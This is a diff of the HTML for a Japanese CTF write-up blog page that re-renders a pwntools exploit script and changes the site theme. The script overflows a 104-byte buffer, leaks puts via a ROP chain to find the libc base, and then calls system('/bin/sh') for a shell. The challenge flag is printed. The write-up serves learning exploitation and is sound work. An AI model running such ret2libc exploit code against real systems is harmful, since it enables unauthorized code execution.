+<span class="giallo-l"><span>    p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">[r]un? </span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-24">    if</span><span class="z-15"> (</span><span>current_attack</span><span class="z-24"> &lt;=</span><span> monster_health</span><span class="z-15">):</span></span>
+<span class="giallo-l"><span class="z-1">        print</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">send attack</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>        p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">a</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-24">    else</span><span class="z-15">:</span></span>
+<span class="giallo-l"><span class="z-1">        print</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">send run</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>        p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">r</span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;"># send ROP payload to execute puts(puts@got) to leak address of puts</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;"># and execute win function again to send next payload</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ROP</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">elf</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">raw</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">A</span><span style="color: #89DDFF;">&#39;*</span><span style="color: #FF9E64;">104</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">raw</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">POP_RDI_NOP_POP_RBP_RET</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">raw</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">elf</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">got</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">puts</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">])</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">raw</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">0x</span><span style="color: #FF9E64;">0</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">raw</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">elf</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">plt</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">puts</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">])</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">raw</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">elf</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">sym</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">_Z3winv</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">])</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">dump</span><span style="color: #9ABDF5;">())</span></span>
-<span class="giallo-l"><span>payload</span><span style="color: #89DDFF;"> =</span><span> rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">chain</span><span style="color: #9ABDF5;">()</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">payload</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span>    p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span></span>
+<span class="giallo-l"><span class="z-24">    if</span><span class="z-15"> &#39;</span><span class="z-20">Congratulations</span><span class="z-15">&#39;</span><span class="z-24"> in f</span><span class="z-20">&#39;</span><span class="z-24">{</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-15">:</span></span>
+<span class="giallo-l"><span class="z-24">        break</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;"># calculate libc base</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span></span>
-<span class="giallo-l"><span>puts_addr</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> u64</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recv</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">6</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">ljust</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">8</span><span style="color: #89DDFF;">,</span><span style="color: #BB9AF7;"> b</span><span style="color: #89DDFF;">&#39;\x00&#39;</span><span style="color: #9ABDF5;">))</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">puts_addr</span><span style="color: #9ABDF5;">))</span></span>
-<span class="giallo-l"><span>libc</span><span style="color: #89DDFF;">.</span><span>address</span><span style="color: #89DDFF;"> =</span><span> puts_addr</span><span style="color: #89DDFF;"> -</span><span> libc</span><span style="color: #89DDFF;">.</span><span>sym</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">puts</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">]</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">libc</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">address</span><span style="color: #9ABDF5;">))</span></span>
+<span class="giallo-l"><span>    cnt</span><span class="z-15">+=</span><span class="z-33">1</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;"># send system(&quot;/bin/sh&quot;)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">warrior? </span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ROP</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">libc</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">raw</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">A</span><span style="color: #89DDFF;">&#39;*</span><span style="color: #FF9E64;">104</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">raw</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">RET</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">raw</span><span style="color: #9ABDF5;">(</span><span style="color: #FF9E64;">POP_RDI_NOP_POP_RBP_RET</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">raw</span><span style="color: #9ABDF5;">(</span><span style="color: #0DB9D7;">next</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">libc</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">search</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">/bin/sh</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)))</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">raw</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">0x</span><span style="color: #FF9E64;">0</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">raw</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">libc</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">sym</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">system</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">])</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">dump</span><span style="color: #9ABDF5;">())</span></span>
-<span class="giallo-l"><span>payload</span><span style="color: #89DDFF;"> =</span><span> rop</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">chain</span><span style="color: #9ABDF5;">()</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">payload</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span class="z-33">POP_RDI_NOP_POP_RBP_RET</span><span class="z-15"> =</span><span class="z-24"> 0x</span><span class="z-33">0000000000402640</span></span>
+<span class="giallo-l"><span class="z-33">RET</span><span class="z-15"> =</span><span class="z-24"> 0x</span><span class="z-33">000000000040201a</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">interactive</span><span style="color: #9ABDF5;">()</span></span></code></pre>
+<span class="giallo-l"><span class="z-5 z-i"># send ROP payload to execute puts(puts@got) to leak address of puts</span></span>
+<span class="giallo-l"><span class="z-5 z-i"># and execute win function again to send next payload</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15"> =</span><span class="z-13"> ROP</span><span class="z-18">(</span><span class="z-25">elf</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15">.</span><span class="z-13">raw</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">A</span><span class="z-15">&#39;*</span><span class="z-33">104</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15">.</span><span class="z-13">raw</span><span class="z-18">(</span><span class="z-33">POP_RDI_NOP_POP_RBP_RET</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15">.</span><span class="z-13">raw</span><span class="z-18">(</span><span class="z-25">elf</span><span class="z-15">.</span><span class="z-25">got</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">puts</span><span class="z-15">&#39;</span><span class="z-18">])</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15">.</span><span class="z-13">raw</span><span class="z-18">(</span><span class="z-24">0x</span><span class="z-33">0</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15">.</span><span class="z-13">raw</span><span class="z-18">(</span><span class="z-25">elf</span><span class="z-15">.</span><span class="z-25">plt</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">puts</span><span class="z-15">&#39;</span><span class="z-18">])</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15">.</span><span class="z-13">raw</span><span class="z-18">(</span><span class="z-25">elf</span><span class="z-15">.</span><span class="z-25">sym</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">_Z3winv</span><span class="z-15">&#39;</span><span class="z-18">])</span></span>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-25">rop</span><span class="z-15">.</span><span class="z-13">dump</span><span class="z-18">())</span></span>
+<span class="giallo-l"><span>payload</span><span class="z-15"> =</span><span> rop</span><span class="z-15">.</span><span class="z-13">chain</span><span class="z-18">()</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-25">payload</span><span class="z-18">)</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span class="z-5 z-i"># calculate libc base</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span></span>
+<span class="giallo-l"><span>puts_addr</span><span class="z-15"> =</span><span class="z-13"> u64</span><span class="z-18">(</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recv</span><span class="z-18">(</span><span class="z-33">6</span><span class="z-18">)</span><span class="z-15">.</span><span class="z-13">ljust</span><span class="z-18">(</span><span class="z-33">8</span><span class="z-15">,</span><span class="z-24"> b</span><span class="z-15">&#39;\x00&#39;</span><span class="z-18">))</span></span>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">puts_addr</span><span class="z-18">))</span></span>
+<span class="giallo-l"><span>libc</span><span class="z-15">.</span><span>address</span><span class="z-15"> =</span><span> puts_addr</span><span class="z-15"> -</span><span> libc</span><span class="z-15">.</span><span>sym</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">puts</span><span class="z-15">&#39;</span><span class="z-18">]</span></span>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">libc</span><span class="z-15">.</span><span class="z-25">address</span><span class="z-18">))</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span class="z-5 z-i"># send system(&quot;/bin/sh&quot;)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">warrior? </span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15"> =</span><span class="z-13"> ROP</span><span class="z-18">(</span><span class="z-25">libc</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15">.</span><span class="z-13">raw</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">A</span><span class="z-15">&#39;*</span><span class="z-33">104</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15">.</span><span class="z-13">raw</span><span class="z-18">(</span><span class="z-33">RET</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15">.</span><span class="z-13">raw</span><span class="z-18">(</span><span class="z-33">POP_RDI_NOP_POP_RBP_RET</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15">.</span><span class="z-13">raw</span><span class="z-18">(</span><span class="z-1">next</span><span class="z-18">(</span><span class="z-25">libc</span><span class="z-15">.</span><span class="z-13">search</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">/bin/sh</span><span class="z-15">&#39;</span><span class="z-18">)))</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15">.</span><span class="z-13">raw</span><span class="z-18">(</span><span class="z-24">0x</span><span class="z-33">0</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>rop</span><span class="z-15">.</span><span class="z-13">raw</span><span class="z-18">(</span><span class="z-25">libc</span><span class="z-15">.</span><span class="z-25">sym</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">system</span><span class="z-15">&#39;</span><span class="z-18">])</span></span>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-25">rop</span><span class="z-15">.</span><span class="z-13">dump</span><span class="z-18">())</span></span>
+<span class="giallo-l"><span>payload</span><span class="z-15"> =</span><span> rop</span><span class="z-15">.</span><span class="z-13">chain</span><span class="z-18">()</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-25">payload</span><span class="z-18">)</span></span>
+<span class="giallo-l"></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">interactive</span><span class="z-18">()</span></span></code></pre>
 <p>フラグ
 <code>dam{w0w_th0s3_sc4ry_m0nster5_are_w3ak}</code></p>
 <hr />
 <h2 id="zhong-warini">終わりに</h2>
 <p>他は解いていないんですか!? -&gt; はい</p>
 
+        </section>
+        
+        
+
+        
+            
+            
+            
+
+            
+        
+            
+            
+            
+
+            
+        
+            
+            
+            
+
+            
+        
+            
+            
+            
+
+            
+        
+        </article>
+</main>
+
+<span id="copy-success" class="hidden">
+        コピーしました！
+    </span>
+    <span id="copy-init" class="hidden">
+        コードをクリップボードにコピー
+    </span>
+    <script defer src="https://figaro-san.github.io/js/copyCodeToClipboard.min.js"></script>
+    </div>
+    <footer>
+    <section>
+        <nav class="socials nav-navs">
+        </nav>
+
+        
+        <nav class="nav-navs">
+        </nav>
+
+        <div class="credits">
+            
+
+            <small>
+                
+                Powered by
+                <a rel=""  href="https://www.getzola.org">Zola</a>
+                と
+                <a rel=""  href="https://github.com/welpo/tabi">tabi</a>
+
+                </small>
         </div>
+    </section>
 
-        
-            <div class="pagination">
-                <div class="pagination__title">
-                    <span class="pagination__title-h">Thanks for reading! Read other posts?</span>
-                    <hr />
-                </div>
-                <div class="pagination__buttons">
-                        <span class="button previous">
-                            <a href="https://figaro-san.github.io/home-network/">
-                                <span class="button__icon">←</span>&nbsp;
-                                <span class="button__text">私のおうちネットワーク環境</span>
-                            </a>
-                        </span>
-                    
-                    
-                        <span class="button next">
-                            <a href="https://figaro-san.github.io/gpn-ctf-2025/">
-                                <span class="button__text">GPN CTF 2025 Writeup</span>&nbsp;
-                                <span class="button__icon">→</span>
-                            </a>
-                        </span>
-                    </div>
-            </div>
-        
-    </div>
-
-    </div>
-
-    
-    <footer class="footer">
-        <div class="footer__inner">
-                <div class="copyright">
-                        <span>© 
-    2026
- Powered by <a href="https://www.getzola.org/">Zola</a></span>
-                    <span class="copyright-theme">
-                        <span class="copyright-theme-sep">:: </span>
-                        Theme: <a href="https://github.com/pawroman/zola-theme-terminimal/">Terminimal</a> by pawroman
-                    </span>
-                </div>
-            </div>
     </footer>
-    
 
-</div>
+
+    
+    
 </body>
 
 </html>
